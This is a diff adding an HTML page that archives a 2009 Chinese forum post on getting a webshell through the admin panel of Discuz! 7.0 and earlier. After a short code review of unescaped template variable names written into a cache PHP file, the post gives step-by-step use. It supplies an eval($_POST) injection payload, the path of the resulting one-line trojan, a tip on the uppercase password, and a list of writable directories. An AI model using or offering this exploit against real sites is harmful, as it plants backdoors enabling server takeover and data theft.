@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Discuz! 7.0 及以下版本后台拿webshell（无需创始人）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Discuz! 7.0 及以下版本后台拿webshell（无需创始人）</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2009-07-14 22:23:37
+
+<br>
+
+浏览：3365
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Discuz! 7.0 及以下版本后台拿webshell（无需创始人）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2009-07-14 22:23:37</span>
+<span class="meta_comments"><a href="articles-1317.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3365</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">我很少关心之类的漏洞，已经很少拿站了，遇到DZ更加只是路过，也没去过多关心DZ的漏洞或者去研究代码；前不久论坛被人留下一个shell，害我检查半天，不过既然遇到了，那就公布出来方便大家。<br>
+<br>
+我先声明：<br>
+1.这个不是我首发，很多牛牛很早之前就发现了，但没人公布，ring04h牛那貌似有个：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fring04h.googlepages.com%2Fdzshell.txt" target="_blank">http://ring04h.googlepages.com/dzshell.txt</a>，估计知道的人很多了，我研究的少，知道迟了，惭愧惭愧；<br>
+2.我从拿到shell的IIS日志知道这里可以利用，即styles.inc.php这个文件，于是看了下，找到利用办法。后来经flyh4t提醒，居然与ring04h的那个方法一样，我落后了...<br>
+<br>
+好了，不废话，看代码：<div id="code0"><pre><code class="php">&lt;?php<br>
+......<br>
+if($newcvar &amp;&amp; $newcsubst) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($db-&gt;result_first("SELECT COUNT(*) FROM {$tablepre}stylevars WHERE variable='$newcvar' AND styleid='$id'")) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; cpmsg('styles_edit_variable_duplicate', '', 'error');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } elseif(!preg_match("/[a-zA-Z_\x7f-\xff][a-zA-Z0-9_\x7f-\xff]*/", $newcvar)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; cpmsg('styles_edit_variable_illegal', '', 'error');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $newcvar = strtolower($newcvar);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $db-&gt;query("INSERT INTO {$tablepre}stylevars (styleid, variable, substitute)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; VALUES ('$id', '$newcvar', '$newcsubst')");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }//插入变量数据，From [url]www.oldjun.com[/url]<br>
+......<br>
+updatecache('styles');//更新缓存（写文件），From [url]www.oldjun.com[/url]<br>
+......<br>
+?&gt;</code></pre></div>这是为某一style风格增加变量的代码，把变量名与变量的值存入数据库，虽然post过来的数据daddslashes了，但入库之后又都是纯净的数据了。<br>
+<br>
+这里涉及到一个正则问题，判断变量名的：!preg_match("/[a-zA-Z_\x7f-\xff][a-zA-Z0-9_\x7f-\xff]*/", $newcvar)，其中“\x7f-\xff”是指ASCII码值在127～255之间的字符，它们经常作为中文字符的首字节出现，所以可以利用其作为中文匹配的标志。于是这个匹配貌似只是允许字母或者中文做变量名，没其他高深的匹配，随便测试了下，一般情况下这个正则等于虚设：<div id="code1"><pre><code class="php">&lt;?php<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $newcvar=$_GET['newcvar'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo $newcvar;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo "&lt;br&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!preg_match("/[a-zA-Z_\x7f-\xff][a-zA-Z0-9_\x7f-\xff]*/", $newcvar)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo "haha";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo 'pass';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ?&gt;</code></pre></div>下面看看updatecache这个函数，在include里的cache.func.php文件里，先从数据库取出来，经过一段处理最终写入文件，具体我不描述了，我只谈谈重点，看一段函数：<div id="code2"><pre><code class="php">function getcachevars($data, $type = 'VAR') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $evaluate = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach($data as $key =&gt; $val) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(is_array($val)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $evaluate .= "\$$key = ".arrayeval($val).";\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $val = addcslashes($val, '\'\\');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $evaluate .= $type == 'VAR' ? "\$$key = '$val';\n" : "define('".strtoupper($key)."', '$val');\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $evaluate;<br>
+}</code></pre></div>啥也不说了，处理了value没处理key，而这个key就是之前我们提交的，干净的存在数据库里的值。关于数组的key，大家可以参考下幻影旅团第三期《高级PHP代码审核技术》(<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.ph4nt0m.org-a.googlepages.com%2FPSTZine_0x03_0x06.txt" target="_blank">http://www.ph4nt0m.org-a.googlepages.com/PSTZine_0x03_0x06.txt</a>)，那篇文章好多地方谈到key的问题，dz这里却忽视了...<br>
+<br>
+于是可以直接拿shell了，利用方法（论坛地址改成自己的），先用管理员帐号登陆后台，无需论坛创始人，管理员等级即可：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fbbs%2Fadmincp.php%3Faction%3Dstyles%26amp%3Boperation%3Dedit%26amp%3Bid%3D1%26amp%3Badv%3D1" target="_blank">http://www.oldjun.com/bbs/admincp.php?action=styles&amp;operation=edit&amp;id=1&amp;adv=1</a><br>
+<br>
+中，最下面有个“自定义模板变量”，变量中填：<div id="code3"><pre><code class="php">OLDJUN', '#999');eval($_POST[cmd]);//</code></pre></div>替换内容随便输入：1111，然后提交，一句话木马就产生了：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fbbs%2Fforumdata%2Fcache%2Fstyle_1.php" target="_blank">http://www.oldjun.com/bbs/forumdata/cache/style_1.php</a><br>
+<br>
+如果你修改的style的id是2的话，对于的shell就是style_2.php。<br>
+<br>
+这个风格模板可以导入导出的，于是有了ring04h的那个dzshell，嫌麻烦可以直接用那个导入风格获取shell。<br>
+<br>
+注：很多人反应连不上一句话，我发现我文章少说了一句：<div id="code4"><pre><code class="php">$evaluate .= $type == 'VAR' ? "\$$key = '$val';\n" : "define('".strtoupper($key)."', '$val');\n";</code></pre></div>这句话是说所有的变量名换成大写的了！<br>
+<br>
+因此请用大写的CMD做为你一句话的密码！<br>
+<br>
+附dz可写目录：<br>
+<br>
+<div class="quote"><blockquote>•附件目录 默认是 ./attachments <br>
+•数据目录 ./forumdata <br>
+•缓存目录 ./forumdata/cache <br>
+•数据目录 ./forumdata/templates<br>
+•主题缓存目录 ./forumdata/threadcaches<br>
+•缓存目录 ./forumdata/logs <br>
+•缓存目录 ./uc_client/data/cache <br>
+•缓存目录 ./uc_server/data<br>
+•缓存目录 ./uc_server/data/cache <br>
+•缓存目录 ./uc_server/data/view<br>
+•缓存目录 ./uc_server/data/avatar <br>
+•缓存目录 ./uc_server/data/logs <br>
+•缓存目录 ./uc_server/data/backup <br>
+•缓存目录 ./uc_server/data/tmp</blockquote></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
